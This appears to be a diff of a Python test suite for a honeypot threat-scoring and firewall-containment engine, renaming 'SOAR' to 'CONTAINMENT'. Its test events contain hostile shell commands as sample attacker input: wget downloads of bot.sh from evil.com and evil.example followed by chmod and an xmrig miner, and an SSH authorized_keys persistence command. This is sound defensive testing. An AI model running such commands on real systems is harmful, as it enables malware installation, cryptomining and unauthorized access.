@@ -1,6 +1,6 @@
 """
 CloudSentinel Stage 1: Comprehensive integration and unit tests.
-Covers: HASSH, MITRE, SOAR, VFS, pipeline, command registry, webhooks, metrics.
+Covers: HASSH, MITRE, CONTAINMENT, VFS, pipeline, command registry, webhooks, metrics.
 """
 
 from __future__ import annotations
@@ -26,7 +26,7 @@ from cloudsentinel.hassh import (
 )
 from cloudsentinel.mitre import MITRE_TECHNIQUES, deobfuscate_bash, match_command, score_command
 from cloudsentinel.pipeline import ClickHouseForwarder, EventEnvelope, EventPipeline, LocalWAL
-from cloudsentinel.soar import SOAREngine
+from cloudsentinel.containment import CONTAINMENTEngine
 from cloudsentinel.stream import LiveStream
 from cloudsentinel.vfs import VirtualFileSystem
 from cloudsentinel.vfs_agent import VFSAgent, VFSContext
@@ -59,15 +59,15 @@ def test_config_tls_settings() -> None:
     assert hasattr(settings.honeypot, "tls_key_file")
 
 
-def test_config_soar_defaults_to_dry_run() -> None:
+def test_config_containment_defaults_to_dry_run() -> None:
     settings = load_settings(
         Path("src/cloudsentinel/configs/usas-production.yaml"),
         Path("src/cloudsentinel/.env"),
     )
-    assert settings.soar.firewall_enabled is True
-    assert settings.soar.firewall_dry_run is True
-    assert settings.soar.risk_threshold == 70
-    assert "169.254.169.254" in settings.soar.allowlist
+    assert settings.containment.firewall_enabled is True
+    assert settings.containment.firewall_dry_run is True
+    assert settings.containment.risk_threshold == 70
+    assert "169.254.169.254" in settings.containment.allowlist
     assert settings.stream.port == 3001
     assert settings.llm.response_policy_enabled is True
     assert settings.llm.llm_safe_fallback_enabled is True
@@ -350,11 +350,11 @@ def test_geoip_public_ip_detection() -> None:
     assert is_public_ip("172.16.0.1") is False
 
 
-# SOAR Tests
+# CONTAINMENT Tests
 
 @pytest.mark.asyncio
-async def test_soar_scores_failed_login() -> None:
-    soar = SOAREngine()
+async def test_containment_scores_failed_login() -> None:
+    containment = CONTAINMENTEngine()
     event = {
         "eventid": "cloudsentinel.login.failed",
         "session": "s1",
@@ -363,14 +363,14 @@ async def test_soar_scores_failed_login() -> None:
         "password": "admin123",
         "country_code": "RU",
     }
-    result = await soar.process_event("s1", event)
+    result = await containment.process_event("s1", event)
     assert result["cloudsentinel_risk_score"] >= 10  # geo bonus
     assert "T1110" in result["cloudsentinel_mitre_techniques"]
 
 
 @pytest.mark.asyncio
-async def test_soar_scores_malicious_command() -> None:
-    soar = SOAREngine()
+async def test_containment_scores_malicious_command() -> None:
+    containment = CONTAINMENTEngine()
     # First: failed login
     event1 = {
         "eventid": "cloudsentinel.login.failed",
@@ -380,7 +380,7 @@ async def test_soar_scores_malicious_command() -> None:
         "password": "toor",
         "country_code": "CN",
     }
-    await soar.process_event("s2", event1)
+    await containment.process_event("s2", event1)
     # Then: malicious command
     event2 = {
         "eventid": "cloudsentinel.command.input",
@@ -389,15 +389,15 @@ async def test_soar_scores_malicious_command() -> None:
         "input": "wget http://evil.com/bot.sh && chmod 777 bot.sh",
         "country_code": "CN",
     }
-    result = await soar.process_event("s2", event2)
+    result = await containment.process_event("s2", event2)
     assert result["cloudsentinel_risk_score"] >= 35
     for tech in ("T1105", "T1222"):
         assert tech in result["cloudsentinel_mitre_techniques"]
 
 
 @pytest.mark.asyncio
-async def test_soar_preserves_precomputed_honeytoken_score() -> None:
-    soar = SOAREngine()
+async def test_containment_preserves_precomputed_honeytoken_score() -> None:
+    containment = CONTAINMENTEngine()
     event = {
         "eventid": "cloudsentinel.honeytoken.access",
         "session": "h1",
@@ -407,75 +407,75 @@ async def test_soar_preserves_precomputed_honeytoken_score() -> None:
         "mitre_techniques": ["T1555"],
         "country_code": "US",
     }
-    result = await soar.process_event("h1", event)
+    result = await containment.process_event("h1", event)
     assert result["cloudsentinel_risk_score"] >= 85
     assert "T1555" in result["cloudsentinel_mitre_techniques"]
 
 
 @pytest.mark.asyncio
-async def test_soar_time_decay() -> None:
-    soar = SOAREngine(decay_rate=100.0)  # Fast decay for testing
+async def test_containment_time_decay() -> None:
+    containment = CONTAINMENTEngine(decay_rate=100.0)  # Fast decay for testing
     event = {
         "eventid": "cloudsentinel.login.failed",
         "session": "s3",
         "src_ip": "1.2.3.4",
         "country_code": "RU",
     }
-    await soar.process_event("s3", event)
+    await containment.process_event("s3", event)
     # Wait for decay
     import asyncio
     await asyncio.sleep(0.2)
     # Second event should have some decay
-    result2 = await soar.process_event("s3", {**event, "eventid": "cloudsentinel.command.input", "input": "ls"})
+    result2 = await containment.process_event("s3", {**event, "eventid": "cloudsentinel.command.input", "input": "ls"})
     # Score should have decayed then added new score
     assert result2["cloudsentinel_risk_score"] >= 0
 
 
 @pytest.mark.asyncio
-async def test_soar_attack_chain_correlation() -> None:
-    soar = SOAREngine()
+async def test_containment_attack_chain_correlation() -> None:
+    containment = CONTAINMENTEngine()
     # Session 1 from same IP
     e1 = {"eventid": "cloudsentinel.login.failed", "session": "c1",
           "src_ip": "5.6.7.8", "country_code": "RU"}
-    await soar.process_event("c1", e1)
+    await containment.process_event("c1", e1)
     # Session 2 from same IP: should get chain bonus
     e2 = {"eventid": "cloudsentinel.login.failed", "session": "c2",
           "src_ip": "5.6.7.8", "country_code": "RU"}
-    result = await soar.process_event("c2", e2)
+    result = await containment.process_event("c2", e2)
     # Should have chain correlation bonus
-    profile = soar.get_ip_profile("5.6.7.8")
+    profile = containment.get_ip_profile("5.6.7.8")
     assert profile["active_sessions"] >= 2
     assert profile["cumulative_risk"] > 0
     assert "T1083" in result["cloudsentinel_mitre_techniques"]
 
 
 @pytest.mark.asyncio
-async def test_soar_ip_profiling() -> None:
-    soar = SOAREngine()
+async def test_containment_ip_profiling() -> None:
+    containment = CONTAINMENTEngine()
     e = {"eventid": "cloudsentinel.session.connect", "session": "p1",
          "src_ip": "9.9.9.9", "country_code": "IR"}
-    await soar.process_event("p1", e)
-    profile = soar.get_ip_profile("9.9.9.9")
+    await containment.process_event("p1", e)
+    profile = containment.get_ip_profile("9.9.9.9")
     assert profile["ip"] == "9.9.9.9"
     assert profile["is_blocked"] is False
     assert "p1" in profile["session_ids"]
 
 
 @pytest.mark.asyncio
-async def test_soar_get_attack_chains() -> None:
-    soar = SOAREngine()
+async def test_containment_get_attack_chains() -> None:
+    containment = CONTAINMENTEngine()
     for i in range(3):
         e = {"eventid": "cloudsentinel.login.failed", "session": f"chain_{i}",
              "src_ip": "1.1.1.1", "country_code": "KP"}
-        await soar.process_event(f"chain_{i}", e)
-    chains = soar.get_attack_chains()
+        await containment.process_event(f"chain_{i}", e)
+    chains = containment.get_attack_chains()
     assert len(chains) >= 1
     assert chains[0]["sessions"] >= 3
 
 
 @pytest.mark.asyncio
-async def test_soar_dry_run_block_does_not_call_iptables() -> None:
-    soar = SOAREngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=True)
+async def test_containment_dry_run_block_does_not_call_iptables() -> None:
+    containment = CONTAINMENTEngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=True)
     event = {
         "eventid": "cloudsentinel.command.input",
         "session": "dry1",
@@ -483,15 +483,15 @@ async def test_soar_dry_run_block_does_not_call_iptables() -> None:
         "country_code": "XX",
         "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh && ./xmrig",
     }
-    result = await soar.process_event("dry1", event)
-    assert result["cloudsentinel_soar_action"] == "dry_run_block"
-    assert soar.get_ip_profile("8.8.8.8")["is_blocked"] is False
+    result = await containment.process_event("dry1", event)
+    assert result["cloudsentinel_containment_action"] == "dry_run_block"
+    assert containment.get_ip_profile("8.8.8.8")["is_blocked"] is False
     assert isinstance(result["mttb_ms"], float)
 
 
 @pytest.mark.asyncio
-async def test_soar_allowlist_never_blocks_admin_private_or_metadata() -> None:
-    soar = SOAREngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=False, allowlist=[
+async def test_containment_allowlist_never_blocks_admin_private_or_metadata() -> None:
+    containment = CONTAINMENTEngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=False, allowlist=[
         "8.8.8.8",
         "127.0.0.1",
         "10.0.0.0/8",
@@ -506,14 +506,14 @@ async def test_soar_allowlist_never_blocks_admin_private_or_metadata() -> None:
         "country_code": "RU",
         "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh && ./xmrig",
     }
-    result = await soar.process_event("allow1", event)
-    assert result["cloudsentinel_soar_action"] == "skip_allowlisted_ip"
+    result = await containment.process_event("allow1", event)
+    assert result["cloudsentinel_containment_action"] == "skip_allowlisted_ip"
     for ip in ("127.0.0.1", "10.1.2.3", "172.16.3.4", "192.168.1.10", "169.254.169.254"):
-        assert soar.is_allowlisted(ip)
+        assert containment.is_allowlisted(ip)
 
 
 @pytest.mark.asyncio
-async def test_soar_active_block_uses_duplicate_check(monkeypatch: pytest.MonkeyPatch) -> None:
+async def test_containment_active_block_uses_duplicate_check(monkeypatch: pytest.MonkeyPatch) -> None:
     calls: list[list[str]] = []
 
     class FakeProc:
@@ -528,7 +528,7 @@ async def test_soar_active_block_uses_duplicate_check(monkeypatch: pytest.Monkey
         return FakeProc(1 if "-C" in args else 0)
 
     monkeypatch.setattr("asyncio.create_subprocess_exec", fake_exec)
-    soar = SOAREngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=False, block_ttl=0)
+    containment = CONTAINMENTEngine(risk_threshold=20, firewall_enabled=True, firewall_dry_run=False, block_ttl=0)
     event = {
         "eventid": "cloudsentinel.command.input",
         "session": "active1",
@@ -536,8 +536,8 @@ async def test_soar_active_block_uses_duplicate_check(monkeypatch: pytest.Monkey
         "country_code": "RU",
         "input": "wget http://evil.example/bot.sh && chmod 777 bot.sh && ./xmrig",
     }
-    result = await soar.process_event("active1", event)
-    assert result["cloudsentinel_soar_action"] == "iptables_block"
+    result = await containment.process_event("active1", event)
+    assert result["cloudsentinel_containment_action"] == "iptables_block"
     assert calls[0][1] == "-C"
     assert calls[1][1] == "-I"
     assert calls[1][3] == "1"
@@ -545,8 +545,8 @@ async def test_soar_active_block_uses_duplicate_check(monkeypatch: pytest.Monkey
 
 
 @pytest.mark.asyncio
-async def test_soar_forces_block_on_persistence_attempt() -> None:
-    soar = SOAREngine(risk_threshold=95, firewall_enabled=True, firewall_dry_run=True)
+async def test_containment_forces_block_on_persistence_attempt() -> None:
+    containment = CONTAINMENTEngine(risk_threshold=95, firewall_enabled=True, firewall_dry_run=True)
     event = {
         "eventid": "cloudsentinel.command.input",
         "session": "persist1",
@@ -554,9 +554,9 @@ async def test_soar_forces_block_on_persistence_attempt() -> None:
         "country_code": "XX",
         "input": "rm -rf .ssh && mkdir .ssh && echo 'ssh-rsa AAAAB3Nza...' >> .ssh/authorized_keys && chmod 600 .ssh/authorized_keys",
     }
-    result = await soar.process_event("persist1", event)
+    result = await containment.process_event("persist1", event)
     assert "T1098" in result["cloudsentinel_mitre_techniques"]
-    assert result["cloudsentinel_soar_action"] == "dry_run_block"
+    assert result["cloudsentinel_containment_action"] == "dry_run_block"
 
 
 @pytest.mark.asyncio
@@ -778,7 +778,7 @@ def test_webhook_format_payload() -> None:
     event = {
         "src_ip": "192.0.2.1",
         "cloudsentinel_risk_score": 85,
-        "cloudsentinel_soar_action": "iptables_block",
+        "cloudsentinel_containment_action": "iptables_block",
         "cloudsentinel_mitre_techniques": ["T1105", "T1059.004"],
         "country_name": "Russia",
         "city": "Moscow",
@@ -859,7 +859,7 @@ def test_clickhouse_forwarder_flattens_redis_event() -> None:
             "country_code": "US",
             "cloudsentinel_risk_score": 85,
             "cloudsentinel_mitre_techniques": ["T1105"],
-            "cloudsentinel_soar_action": "dry_run_block",
+            "cloudsentinel_containment_action": "dry_run_block",
             "mttb_ms": 12.5,
             "block_command": "/sbin/iptables -A INPUT -s 8.8.8.8 -j DROP",
             "timestamp": 1710000000.123,
@@ -967,9 +967,9 @@ def test_deploy_uses_module_entrypoint() -> None:
     assert "pip install -r ${SENSOR_HOME}/requirements.txt" in source
     assert "redis-server" in source
     assert "CLICKHOUSE_ENABLED=true" in source
-    assert "SOAR_FIREWALL_DRY_RUN=false" in source
+    assert "CONTAINMENT_FIREWALL_DRY_RUN=false" in source
     assert "MGMT_SSH_PORT=22222" in source
-    assert "SOAR_ALLOWLIST" in source
+    assert "CONTAINMENT_ALLOWLIST" in source
     assert "STREAM_ENABLED=true" in source
 
 
@@ -1048,7 +1048,7 @@ def test_admin_api_sessions_fallback_enriches_ip(monkeypatch: pytest.MonkeyPatch
     settings.admin.token = SecretStr("test-token")
     pipeline = EventPipeline(settings.redis)
 
-    class SoarStub:
+    class ContainmentStub:
         _mem_ip_sessions = {"8.8.8.8": {"sess-1"}}
 
         @staticmethod
@@ -1072,7 +1072,7 @@ def test_admin_api_sessions_fallback_enriches_ip(monkeypatch: pytest.MonkeyPatch
             "timezone": "America/Los_Angeles",
         },
     )
-    app = create_admin_app(settings, pipeline, soar=SoarStub())
+    app = create_admin_app(settings, pipeline, containment=ContainmentStub())
     client = TestClient(app)
 
     response = client.get("/sessions", headers={"Authorization": "Bearer test-token"})
